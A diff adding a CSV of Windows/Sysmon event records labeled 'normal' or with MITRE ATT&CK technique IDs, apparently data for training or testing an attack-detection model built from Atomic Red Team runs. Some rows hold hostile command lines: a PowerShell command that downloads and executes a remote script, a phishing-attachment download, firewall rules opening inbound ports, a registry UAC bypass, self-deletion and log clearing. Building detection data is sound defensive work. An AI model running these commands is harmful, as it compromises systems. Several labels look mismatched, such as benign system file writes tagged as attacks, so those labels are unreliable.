@@ -1,0 +1,111 @@
+text,label
+eid4624    ,normal
+eid1 C:\\Windows\\SysWOW64\\net1.exe C:\\Windows\\SysWOW64\\net.exe C:\\Windows\\system32\\net1 accounts ,T1087
+eid1 C:\\Windows\\SysWOW64\\net.exe C:\\Program Files (x86)\\ossec-agent\\wazuh-agent.exe net user administrator ,T1087
+eid1 C:\\Windows\\SysWOW64\\net.exe C:\\Program Files (x86)\\ossec-agent\\wazuh-agent.exe net user administrator ,T1087
+eid1 C:\\Windows\\SysWOW64\\net1.exe C:\\Windows\\SysWOW64\\net.exe C:\\Windows\\system32\\net1 user administrator ,T1087
+eid1 C:\\Windows\\SysWOW64\\net.exe C:\\Program Files (x86)\\ossec-agent\\wazuh-agent.exe net.exe accounts ,T1087
+eid7040    ,normal
+eid4624    ,normal
+"eid1 C:\\Windows\\System32\\cmd.exe C:\\Windows\\System32\\RuntimeBroker.exe \""C:\\Windows\\System32\\cmd.exe\"" ",T1059.003
+eid7 C:\\Windows\\System32\\sppsvc.exe   ,T1053.005
+eid11 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\mscorsvw.exe   C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\Temp\\12b4-0\\PresentationFramework.Aero2.dll,T1570
+eid11 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\mscorsvw.exe   C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\Temp\\1124-0\\System.Configuration.Install.dll,T1570
+eid11 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\mscorsvw.exe   C:\\Windows\\assembly\\NativeImages_v4.0.30319_64\\Temp\\11f4-0\\System.Management.dll,T1570
+eid11 C:\\Windows\\SysWOW64\\WindowsPowerShell\\v1.0\\powershell.exe   C:\\Windows\\Temp\\__PSScriptPolicyTest_t0dhuj2h.evf.ps1,T1105
+eid11 C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\mscorsvw.exe   C:\\Windows\\assembly\\NativeImages_v4.0.30319_32\\Temp\\15c8-0\\WindowsBase.dll,T1570
+eid16384    ,normal
+eid4624    ,normal
+eid11 C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\mscorsvw.exe   C:\\Windows\\assembly\\NativeImages_v4.0.30319_32\\Temp\\106c-0\\PresentationFramework.Aero2.dll,T1570
+eid11 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   C:\\Users\\USER\\AppData\\Local\\Temp\\__PSScriptPolicyTest_x2c41yxs.d3y.ps1,T1105
+eid11 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   C:\\Users\\USER\\splunkd.exe,T1105
+"eid1 C:\\Windows\\System32\\net.exe C:\\Windows\\System32\\cmd.exe net  localgroup \""Users\"" ",T1059.003
+eid1 C:\\Windows\\System32\\net.exe C:\\Windows\\System32\\cmd.exe net  localgroup ,T1059.003
+eid1 C:\\Windows\\System32\\net.exe C:\\Windows\\System32\\cmd.exe net  user ,T1059.003
+eid1 C:\\Windows\\System32\\net.exe C:\\Windows\\System32\\cmd.exe net  localgroup ,T1059.003
+eid11 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   C:\\Users\\USER\\splunkd.exe,T1105
+eid11 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   C:\\Users\\USER\\AppData\\Local\\Temp\\__PSScriptPolicyTest_fcpnmnyc.x1s.ps1,T1105
+eid7 C:\\Windows\\System32\\svchost.exe   ,T1053.005
+eid13 C:\\Windows\\system32\\services.exe   HKLM\\System\\CurrentControlSet\\Services\\Fax\\ImagePath,T1543.003
+eid11 C:\\Windows\\system32\\svchost.exe   C:\\Windows\\SoftwareDistribution\\Download\\HEX\\Metadata\\dpx.dll,T1574.001
+eid11 C:\\Windows\\system32\\svchost.exe   C:\\Windows\\SoftwareDistribution\\Download\\HEX\\Metadata\\Mitigation.dll,T1574.001
+eid11 C:\\Windows\\system32\\svchost.exe   C:\\Windows\\SoftwareDistribution\\Download\\HEX\\Metadata\\UAOneSettings.dll,T1574.001
+eid11 C:\\Windows\\system32\\svchost.exe   C:\\Windows\\SoftwareDistribution\\Download\\HEX\\Metadata\\wcp.dll,T1574.001
+eid11 C:\\Windows\\system32\\svchost.exe   C:\\Windows\\SoftwareDistribution\\Download\\HEX\\Metadata\\WinREAgent.dll,T1574.001
+eid7 C:\\Windows\\System32\\svchost.exe   ,T1053.005
+"eid1 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe C:\\Users\\USER\\splunkd.exe powershell.exe -ExecutionPolicy Bypass -C \""$startupClass = Get-CimClass -ClassName Win32_ProcessStartup;$startupInfo = New-CimInstance -CimClass $startupClass -Property @{ShowWindow = 0} -ClientOnly;$processClass = Get-CimClass -ClassName Win32_Process;Invoke-CimMethod -CimClass $processClass -MethodName Create -Arguments @{    Commandline = 'cmd.exe /c \\\""timeout /nobreak /t 10 &gt;nul 2&gt;nul &amp; del /f C:\\Users\\USER\\splunkd.exe\\\""';    ProcessStartupInformation = [CimInstance]$startupIn",T1070.004
+"eid1 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe C:\\Users\\USER\\splunkd.exe powershell.exe -ExecutionPolicy Bypass -C \""Remove-Item -path $env:TEMP\\deleteme_T1551.004\"" ",T1070.004
+"eid1 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe C:\\Users\\USER\\splunkd.exe powershell.exe -ExecutionPolicy Bypass -C \""$startupClass = Get-CimClass -ClassName Win32_ProcessStartup;$startupInfo = New-CimInstance -CimClass $startupClass -Property @{ShowWindow = 0} -ClientOnly;$processClass = Get-CimClass -ClassName Win32_Process;Invoke-CimMethod -CimClass $processClass -MethodName Create -Arguments @{    Commandline = 'cmd.exe /c \\\""timeout /nobreak /t 10 &gt;nul 2&gt;nul &amp; del /f C:\\Users\\USER\\splunkd.exe\\\""';    ProcessStartupInformation = [CimInstance]$startupIn",T1070.004
+eid104    ,T1070
+"eid1 C:\\Windows\\System32\\netsh.exe C:\\Windows\\System32\\cmd.exe netsh  advfirewall firewall add rule name=\""RDPPORTLatest-TCP-In\"" dir=in action=allow protocol=TCP localport=4489 ",T1562.004
+eid7 C:\\Windows\\Temp\\GUID\\DismHost.exe   ,T1546.011
+eid13 C:\\Windows\\system32\\services.exe   HKLM\\System\\CurrentControlSet\\Services\\BcastDVRUserService_ae2a4\\ImagePath,T1543.003
+eid13 C:\\Windows\\system32\\services.exe   HKLM\\System\\CurrentControlSet\\Services\\BluetoothUserService_ae2a4\\ImagePath,T1543.003
+eid13 C:\\Windows\\system32\\services.exe   HKLM\\System\\CurrentControlSet\\Services\\DevicePickerUserSvc_ae2a4\\ImagePath,T1543.003
+eid13 C:\\Windows\\system32\\services.exe   HKLM\\System\\CurrentControlSet\\Services\\UserDataSvc_ae2a4\\ImagePath,T1543.003
+"eid1 C:\\Windows\\SysWOW64\\SecEdit.exe C:\\Windows\\SysWOW64\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\system32\\SecEdit.exe\"" /export /cfg C:\\Windows\\TEMP/secexport.cfg ",T1059.001
+eid7 C:\\Windows\\System32\\svchost.exe   ,T1053.005
+eid7 C:\\Windows\\System32\\taskhostw.exe   ,T1053.005
+"eid1 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe C:\\Users\\USER\\splunkd.exe powershell.exe -ExecutionPolicy Bypass -C \""[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; IEX (iwr \\\""https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\\\"" -UseBasicParsing); $macrocode = \\\""   Open `\\\""C:\\Users\\USER\\art.jse`\\\"" For Output As #1`n   Write #1, `\\\""WScript.Quit`\\\""`n   Close #1`n   Shell`$ `\\\""ping IPADDR`\\\""`n\\\""; Invoke-MalDoc -macroCode $macrocode -officeProduct \\\""Word\\\""\""",T1059.001
+eid7 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\mscorsvw.exe   ,T1059.001
+eid7 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\mscorsvw.exe   ,T1059.001
+eid1 C:\\Windows\\System32\\reg.exe C:\\Windows\\System32\\cmd.exe REG  ADD HKCU\\Software\\Classes\\CLSID\\GUID\\InProcServer32 /ve /t REG_SZ /d C:\\IDontExist.dll /f ,T1027
+eid7 C:\\Users\\USER\\AppData\\Roaming\\updater.exe   ,T1059.001
+"eid1 C:\\Windows\\System32\\wscript.exe C:\\Windows\\System32\\cmd.exe \""C:\\Windows\\System32\\WScript.exe\"" \""C:\\Users\\USER\\AppData\\Local\\Temp\\T1036.003_masquerading.png.vbs\"" ",T1059
+"eid1 C:\\Windows\\System32\\wscript.exe C:\\Windows\\System32\\cmd.exe \""C:\\Windows\\System32\\WScript.exe\"" \""C:\\Users\\USER\\AppData\\Local\\Temp\\T1036.003_masquerading.xls.vbs\"" ",T1059
+"eid1 C:\\Windows\\System32\\reg.exe C:\\Windows\\System32\\cmd.exe reg  add \""HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\"" /v TerminateOnDesktopSwitch /t REG_DWORD /d 0 /f ",T1027
+"eid1 C:\\Windows\\System32\\reg.exe C:\\Windows\\System32\\cmd.exe reg  add \""HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\"" /v StartEXE /t REG_SZ /d C:\\WINDOWS\\system32\\cmd.exe /f ",T1027
+"eid1 C:\\Windows\\System32\\reg.exe C:\\Windows\\System32\\cmd.exe reg  add \""HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\"" /v Configuration /t REG_SZ /d malware_test /f ",T1027
+eid7 C:\\Windows\\Temp\\GUID\\DismHost.exe   ,T1546.011
+"eid1 C:\\Windows\\System32\\reg.exe C:\\Windows\\System32\\cmd.exe reg  add \""HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Accessibility\\ATs\\malware_test\"" /v TerminateOnDesktopSwitch /t REG_DWORD /d 0 /f ",T1027
+eid104    ,T1070
+eid104    ,T1070
+eid1102    ,T1070
+eid10    C:\\Windows\\Explorer.EXE,T1055
+"eid1 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe C:\\Users\\USER\\splunkd.exe powershell.exe -ExecutionPolicy Bypass -C \""$url = 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1566.001/bin/PhishingAttachment.xlsm'; [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12; Invoke-WebRequest -Uri $url -OutFile $env:TEMP\\PhishingAttachment.xlsm\"" ",T1070.004
+eid1 C:\\Windows\\System32\\cscript.exe C:\\Windows\\System32\\cmd.exe cscript  //E:Jscript C:\\Users\\USER\\AppData\\Local\\Temp\\OSTapGet.js ,T1059
+eid3 C:\\Windows\\System32\\cscript.exe   ,T1095
+"eid1 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\"" /noconfig /fullpaths @\""C:\\Users\\USER\\AppData\\Local\\Temp\\n2105z25\\n2105z25.cmdline\"" ",T1027.004
+"eid1 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\"" /noconfig /fullpaths @\""C:\\Users\\USER\\AppData\\Local\\Temp\\2sskdjo4\\2sskdjo4.cmdline\"" ",T1027.004
+"eid1 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\"" /noconfig /fullpaths @\""C:\\Users\\USER\\AppData\\Local\\Temp\\4s5kd2vq\\4s5kd2vq.cmdline\"" ",T1027.004
+"eid1 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\"" /noconfig /fullpaths @\""C:\\Users\\USER\\AppData\\Local\\Temp\\udkkppqs\\udkkppqs.cmdline\"" ",T1027.004
+eid1 C:\\Users\\USER\\AppData\\Roaming\\updater.exe C:\\Windows\\System32\\cmd.exe C:\\Users\\USER\\AppData\\Roaming\\updater.exe  -Command exit ,T1070.004
+eid1 C:\\Users\\USER\\AppData\\Local\\Temp\\T1036.003_masquerading.ps1.exe C:\\Windows\\System32\\cmd.exe C:\\Users\\USER\\AppData\\Local\\Temp\\T1036.003_masquerading.ps1.exe ,T1059
+"eid1 C:\\Windows\\System32\\wscript.exe C:\\Windows\\System32\\cmd.exe \""C:\\Windows\\System32\\WScript.exe\"" \""C:\\Users\\USER\\AppData\\Local\\Temp\\T1036.003_masquerading.xls.vbs\"" ",T1059
+"eid1 C:\\Windows\\System32\\netsh.exe C:\\Windows\\System32\\cmd.exe netsh  advfirewall firewall add rule name=\""RDPPORTLatest-TCP-In\"" dir=in action=allow protocol=TCP localport=4489 ",T1562.004
+eid7 C:\\Windows\\Temp\\GUID\\DismHost.exe   ,T1546.011
+eid7 C:\\Windows\\Temp\\GUID\\DismHost.exe   ,T1546.011
+eid7 C:\\Windows\\Temp\\GUID\\DismHost.exe   ,T1546.011
+eid104    ,T1070
+eid3 C:\\Windows\\System32\\svchost.exe   ,T1021.006
+eid3 System   ,T1021.006
+eid3 C:\\Windows\\System32\\svchost.exe   ,T1021.006
+"eid1 C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\"" /noconfig /fullpaths @\""C:\\Users\\USER\\AppData\\Local\\Temp\\j2tknswu\\j2tknswu.cmdline\"" ",T1027.004
+eid10    C:\\Windows\\Explorer.EXE,T1055
+eid3 System   ,T1021.006
+eid10    C:\\Windows\\Explorer.EXE,T1055
+eid3 System   ,T1021.006
+eid10    C:\\Windows\\Explorer.EXE,T1055
+eid10    C:\\Windows\\Explorer.EXE,T1055
+eid1 C:\\Windows\\System32\\whoami.exe C:\\Windows\\System32\\wscript.exe whoami ,T1059.005
+"eid1 C:\\Windows\\System32\\netsh.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\system32\\netsh.exe\"" advfirewall firewall add rule \""name=Atomic Test\"" dir=in action=allow program=C:\\Users\\USER\\AtomicTest.exe enable=yes ",T1562.004
+eid3 C:\\Windows\\System32\\wscript.exe   ,T1095
+"eid1 C:\\Windows\\System32\\ComputerDefaults.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\System32\\ComputerDefaults.exe\"" ",T1548.002
+eid13 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   HKU\\SID_Classes\\ms-settings\\shell\\open\\command\\DelegateExecute,T1548.002
+eid13 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   HKU\\SID_Classes\\ms-settings\\shell\\open\\command\\(Default),T1548.002
+"eid1 C:\\Windows\\System32\\netsh.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\system32\\netsh.exe\"" advfirewall firewall add rule \""name=Atomic Test\"" dir=in action=allow program=C:\\Users\\USER\\AtomicTest.exe enable=yes ",T1562.004
+"eid1 C:\\Windows\\System32\\netsh.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\system32\\netsh.exe\"" advfirewall firewall add rule \""name=Atomic Test\"" dir=in action=allow program=C:\\Users\\USER\\AtomicTest.exe enable=yes ",T1562.004
+eid13 C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe   HKU\\SID_Classes\\ms-settings\\shell\\open\\command\\(Default),T1548.002
+"eid1 C:\\Windows\\System32\\ComputerDefaults.exe C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe \""C:\\Windows\\System32\\ComputerDefaults.exe\"" ",T1548.002
+eid1 C:\\Windows\\System32\\whoami.exe C:\\Windows\\System32\\wscript.exe whoami ,T1059.005
+eid3 C:\\Windows\\System32\\cscript.exe   ,T1095
+eid3 C:\\Windows\\System32\\cscript.exe   ,T1095
+eid3 C:\\Windows\\System32\\cscript.exe   ,T1095
+eid1 C:\\Windows\\System32\\whoami.exe C:\\Windows\\System32\\wscript.exe whoami ,T1059.005
+eid1 C:\\Windows\\System32\\whoami.exe C:\\Windows\\System32\\wscript.exe whoami ,T1059.005
+eid1 C:\\Windows\\System32\\whoami.exe C:\\Windows\\System32\\wscript.exe whoami ,T1059.005
+eid11 C:\\WINDOWS\\System32\\spoolsv.exe   C:\\Windows\\System32\\spool\\drivers\\W32X86\\3\\New\\PrintConfig.dll,T1574.010
+eid11 C:\\WINDOWS\\System32\\spoolsv.exe   C:\\Windows\\System32\\spool\\drivers\\x64\\3\\New\\PCL5URES.DLL,T1574.010
+eid11 C:\\WINDOWS\\System32\\spoolsv.exe   C:\\Windows\\System32\\spool\\drivers\\x64\\3\\New\\UNIDRVUI.DLL,T1574.010
+eid11 C:\\WINDOWS\\System32\\spoolsv.exe   C:\\Windows\\System32\\spool\\drivers\\x64\\3\\New\\FXSUI.DLL,T1574.010
+eid11 C:\\WINDOWS\\System32\\spoolsv.exe   C:\\Windows\\System32\\spool\\drivers\\x64\\3\\New\\FXSUI.DLL,T1574.010
